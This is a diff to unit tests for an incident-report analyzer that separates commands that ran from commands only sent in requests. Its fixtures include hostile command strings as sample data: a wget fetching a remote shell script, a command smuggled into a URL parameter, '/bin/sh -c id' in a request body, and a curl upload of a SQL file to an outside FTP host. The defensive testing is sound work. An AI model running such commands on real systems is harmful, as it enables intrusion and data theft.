@@ -107,8 +107,8 @@ class IncidentReportTest(unittest.TestCase):
 
                 def line(label):
                     return next(x for x in lines if label in x)
-                self.assertIn("Command injection", line("Commands run"))
-                self.assertIn("web-01", line("Commands run"))
+                self.assertIn("Command injection", line("Commands"))
+                self.assertIn("web-01", line("Commands"))
                 self.assertIn("db_password", line("Credentials in clear"))
                 self.assertIn("private key", line("Credentials in clear"))
                 self.assertIn("after the first command", line("Credentials in clear"))
@@ -116,11 +116,13 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn("ET WEB_SERVER SQL Injection Attempt", line("IDS alerts"))
                 self.assertNotIn("Not seen", self.summary_of(text))
 
-    def test_summary_shows_the_command_that_ran(self):
-        # whether only remote commands ran is read from the command itself, not from a count of patterns
+    def test_summary_shows_the_command_and_whether_it_ran(self):
+        # whether only remote commands ran is read from the command itself, not from a count of patterns; a command
+        # injected in a request is an attempt, not one shown to have run
         for name, text in self.both():
             with self.subTest(name):
-                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands run" in x)
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x)
+                self.assertIn("1 event was sent in a request, not shown to have run", cmd)
                 self.assertIn(html.escape(f"wget http://{EXT}/x.sh") if name == "html" else f"wget http://{EXT}/x.sh",
                               cmd)
                 self.assertIn("in parameter q of /cgi-bin/x.cgi", cmd)   # where it sat: run, or only carried
@@ -128,7 +130,7 @@ class IncidentReportTest(unittest.TestCase):
     def test_a_single_moment_is_one_time_not_a_range(self):
         for name, text in self.both():
             with self.subTest(name):
-                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands run" in x)
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands" in x)
                 self.assertIn("at 2026-10-21 17:20:00 UTC", cmd)
                 self.assertNotIn("to 2026-10-21 17:20:00 UTC", cmd)
                 self.assertIn("when: 2026-10-21 17:00:00 UTC; 1 event", text)
@@ -299,6 +301,28 @@ class EvidenceTextTest(unittest.TestCase):
         # a command carried by a request is not one that ran: the request that carried it stays named
         self.assertEqual(where, "outside the URL of POST /v1/chat/completions")
 
+    def test_a_structured_request_record_names_the_request_that_carried_a_match(self):
+        # field digest v9: 12 of 14 command matches in JSON request records (method and uri fields, no request line)
+        # said nothing of where they sat, so commands sent in a request body read as commands run
+        from voyager.analyzers import incident
+        rec = {"@timestamp": "2026-10-21T17:00:00Z", "client_ip": "203.0.113.7", "host": "api.example.org",
+               "method": "POST", "uri": "/v1/chat/completions", "action": "allowed", "user_agent": "python/3"}
+        payload, where = incident.isolate(json.dumps(dict(rec, body="text x; /bin/sh -c id")), "web.cmd")
+        self.assertIn("/bin/sh -c id", payload)
+        self.assertEqual(where, "outside the URL of POST /v1/chat/completions")
+        payload, where = incident.isolate(json.dumps(dict(rec, uri="/run?q=a;wget http://203.0.113.9/x")),
+                                          "web.cmd")
+        self.assertEqual((payload, where), ("a;wget http://203.0.113.9/x", "in parameter q of /run"))
+
+    def test_an_upload_match_is_one_command(self):
+        # field digest v9: "curl ... -T" matched from the first curl of a long field to a later command's upload,
+        # and the evidence was the whole span
+        from voyager.analyzers import incident
+        text = ("history: curl -sk https://example.org/a -o /tmp/a; ls -la /tmp; " + "echo step; " * 30
+                + "curl -T /tmp/a.sql ftp://203.0.113.9/ done")
+        out = incident.excerpt(text, "leak.tool")
+        self.assertTrue(out.startswith("… curl -T /tmp/a.sql"), out)
+
     def test_escaped_line_breaks_read_as_spaces(self):
         # field digest: a JSON body inside a JSON event showed "python3 -V\\n[2] /usr/bin/perl"
         from voyager.analyzers import incident
@@ -330,6 +354,21 @@ class SummaryPartsTest(unittest.TestCase):
         text = incident.link_sentence(s)
         self.assertIn("both hold 203.0.113.9 and 2 other shared indicators (listed under indicators).", text)
         self.assertNotIn("198.51.100.1", text)
+
+    def test_commands_are_told_apart_by_how_they_were_seen(self):
+        # owner: tell whether commands ran or the account was only used for remote calls; field digest v9 mixed
+        # processes a host ran with commands sent in request bodies under one "Commands run"
+        from voyager.analyzers import incident
+
+        def g(text, count, where):
+            return {"pattern": text, "items": [(text, count, 0)], "count": count, "where": where}
+        s = {"n": 2, "f": {"title": "Command injection", "t0": 0},
+             "patterns": [g("curl -s x", 4, "run as a process"), g("id", 1, "run as a process"),
+                          g("a; id", 2, "outside the URL of POST /v1/x"), g("b | sh", 1, "")]}
+        self.assertEqual(incident.how_commands_were_seen([s]),
+                         '5 events ran as processes, most common "curl -s x" and 1 other pattern; 2 events were sent '
+                         'in requests, not shown to have run: "a; id" outside the URL of POST /v1/x; 1 event was '
+                         'seen in a log: "b | sh"')
 
     def test_credential_kinds_are_named_from_the_masked_evidence(self):
         from voyager.analyzers import incident
@@ -413,8 +452,8 @@ class NoLinkTest(unittest.TestCase):
         self.assertIn("no later step links", sit)
         self.assertNotIn("most likely led to", md)
         # generic: an investigation without commands or credentials says so in one line, no empty answers
-        self.assertIn("Not seen: commands run, credentials in clear.", sit)
-        self.assertNotIn("Commands run:", sit)
+        self.assertIn("Not seen: commands, credentials in clear.", sit)
+        self.assertNotIn("Commands:", sit)
 
     def test_context_only_action_does_not_point_at_steps(self):
         # generic: an investigation with spikes but no attack steps has no "steps above" to blame
